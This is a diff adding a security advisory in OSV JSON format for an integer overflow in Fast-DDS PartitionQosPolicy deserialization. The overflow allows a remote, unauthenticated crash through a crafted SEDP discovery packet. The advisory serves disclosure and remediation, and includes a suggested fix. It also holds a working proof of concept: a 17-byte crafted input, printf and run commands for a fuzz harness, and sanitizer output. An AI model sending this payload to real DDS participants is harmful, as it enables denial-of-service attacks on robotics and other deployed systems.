@@ -1,0 +1,38 @@
+{
+  "schema_version": "1.6.0",
+  "id": "GHSA-8g7x-c9fg-g6mh",
+  "modified": "2026-09-29T17:08:40Z",
+  "published": "2026-09-07T08:12:19Z",
+  "aliases": [
+    "CVE-2026-102681"
+  ],
+  "summary": "Integer overflow in PartitionQosPolicy deserialization leads to out-of-bounds read (unauthenticated remote DoS on non-secure participants)",
+  "details": "### Summary\r\nThe bounds check in `QosPoliciesSerializer<PartitionQosPolicy>::read_content_from_cdr_message` uses 32-bit arithmetic that can wrap. An unauthenticated remote peer can send a crafted SEDP endpoint-discovery message (`DATA(r)` / `DATA(w)`) containing a `PID_PARTITION` QoS parameter whose `partition_size` field is close to `0xFFFFFFFF`. The check `cdr_message->pos + partition_size > cdr_message->length` overflows and passes, after which `partition_str[partition_size - 1]` reads ~4 GB out of bounds, crashing the participant (SIGBUS/SIGSEGV). No security, authentication, or QoS matching is required.\r\n\r\nThis is a residual integer-overflow flaw in the code that commit `aeba2db3` (\"Fix several deserialization CVEs\") added to fix CVE-2026-55063 (partition null-terminator) and CVE-2026-49861 (unbounded allocation). The overflow variant is not covered by either fix, and the regression test shipped with that commit (`BuiltinDataSerializationTests.msg_partition_oob_strlen`) uses `partition_size = 4`, so it does not exercise this path.\r\n\r\n### Details\r\nFile: `src/cpp/fastdds/core/policy/QosPoliciesSerializer.hpp`, `QosPoliciesSerializer<PartitionQosPolicy>::read_content_from_cdr_message` (approx. lines 617–662):\r\n\r\n```cpp\r\nuint32_t num_partitions = 0;\r\nbool valid = rtps::CDRMessage::readUInt32(cdr_message, &num_partitions);\r\n\r\nfor (size_t i = 0; i < num_partitions; ++i)\r\n{\r\n    uint32_t partition_size, alignment;\r\n    valid &= rtps::CDRMessage::readUInt32(cdr_message, &partition_size);   // (A) attacker-controlled u32\r\n\r\n    if (!valid || cdr_message->pos + partition_size > cdr_message->length) // (B) u32 addition OVERFLOWS\r\n    {\r\n        return false;\r\n    }\r\n    ...\r\n    const char* partition_str = reinterpret_cast<const char*>(&cdr_message->buffer[cdr_message->pos]);\r\n    if (partition_str[partition_size - 1] != '\\0')   // (C) reads buffer[pos + partition_size - 1] OOB\r\n    {\r\n        return false;\r\n    }\r\n    ...\r\n}\r\n```\r\n\r\n- **(A)** `partition_size` is fully attacker-controlled (read straight from the wire).\r\n- **(B)** `cdr_message->pos` and `partition_size` are both `uint32_t`; the sum is computed in 32-bit arithmetic. With `partition_size = 0xFFFFFFFF`, `pos + 0xFFFFFFFF` wraps to `pos - 1`, which is `<= length`, so the guard passes.\r\n- **(C)** `partition_str[partition_size - 1]` == `buffer[pos + 0xFFFFFFFE]` dereferences ~4 GB past the receive buffer → unmapped memory → SIGBUS/SIGSEGV.\r\n\r\nBecause the offset is ~4 GB it reliably lands in unmapped memory regardless of receive-buffer slack, i.e. a reliable remote crash. Reached via `ReaderProxyData::read_from_cdr_message` and `WriterProxyData::read_from_cdr_message` → `ParameterList::readParameterListfromCDRMsg` on receipt of SEDP discovery data, **before any endpoint QoS matching**.\r\n\r\n**Suggested fix** (avoid the 32-bit overflow; `pos <= length` holds after a successful `readUInt32`):\r\n```cpp\r\nif (!valid ||\r\n        cdr_message->pos > cdr_message->length ||\r\n        partition_size > cdr_message->length - cdr_message->pos)\r\n{\r\n    return false;\r\n}\r\n```\r\nAdditionally consider clamping `num_partitions` against `parameter_length` before the loop.\r\n\r\n### PoC\r\nReproduced with an AddressSanitizer build of the in-tree libFuzzer harness `fuzz/C++/fuzz_proxy_cdr`, which drives `ReaderProxyData::read_from_cdr_message` exactly as the SEDP reader does.\r\n\r\nMinimal 17-byte input (byte 0 = harness deserializer selector `0x01` = ReaderProxyData; the rest is the CDR-serialized parameter list):\r\n\r\n```\r\n01 00 03 00 00 29 00 08 00 01 00 00 00 ff ff ff ff\r\n│  └─ encap ─┘ └PID┘ └len┘ └num_parts=1┘ └part_size┘\r\nsel  PL_CDR_LE 0x0029  8                 = 0xFFFFFFFF\r\n```\r\n\r\nRun:\r\n```\r\nprintf '\\x01\\x00\\x03\\x00\\x00\\x29\\x00\\x08\\x00\\x01\\x00\\x00\\x00\\xff\\xff\\xff\\xff' > poc.bin\r\n./fuzz_proxy_cdr poc.bin\r\n```\r\n\r\nObserved:\r\n```\r\nERROR: AddressSanitizer: BUS on unknown address\r\n #0 QosPoliciesSerializer<PartitionQosPolicy>::read_content_from_cdr_message  QosPoliciesSerializer.hpp:650\r\n #1 QosPoliciesSerializer<PartitionQosPolicy>::read_from_cdr_message          QosPoliciesSerializer.hpp:80\r\n #2 ReaderProxyData::read_from_cdr_message(...)::$_0::operator()              ReaderProxyData.cpp:894\r\n #3 ParameterList::readParameterListfromCDRMsg<...>                           ParameterList.hpp:142\r\n #4 ReaderProxyData::read_from_cdr_message                                    ReaderProxyData.cpp:1376\r\nSUMMARY: AddressSanitizer: BUS QosPoliciesSerializer.hpp:650\r\n```\r\n\r\nOn the wire, the 4-byte-encapsulation + parameter-list block above is the `serializedData` of an RTPS `DATA` submessage sent to the builtin SEDP subscriptions reader (or publications reader for the `WriterProxyData`/`DATA(w)` variant). A single crafted RTPS packet to the victim's SEDP unicast/multicast locator triggers it; no discovery handshake is required.\r\n\r\n### Impact\r\nOut-of-bounds read (CWE-190 → CWE-125) causing a **remote, unauthenticated denial of service**: a single crafted SEDP packet crashes the target participant (and its hosting process). Affects any default, **non-secure** Fast-DDS deployment (no DDS-Security / authentication needed). No confidentiality or integrity impact (the out-of-bounds byte is only used in a comparison before the crash).\r\n",
+  "affected": [
+    {
+      "package": {
+        "ecosystem": "ROS:rolling",
+        "name": "fastdds"
+      },
+      "ranges": [
+        {
+          "type": "ECOSYSTEM",
+          "events": [
+            {
+              "introduced": "0"
+            },
+            {
+              "last_affected": "3.6.2"
+            }
+          ]
+        }
+      ]
+    }
+  ],
+  "references": [
+    {
+      "type": "ADVISORY",
+      "url": "https://github.com/eProsima/Fast-DDS/security/advisories/GHSA-8g7x-c9fg-g6mh"
+    }
+  ]
+}
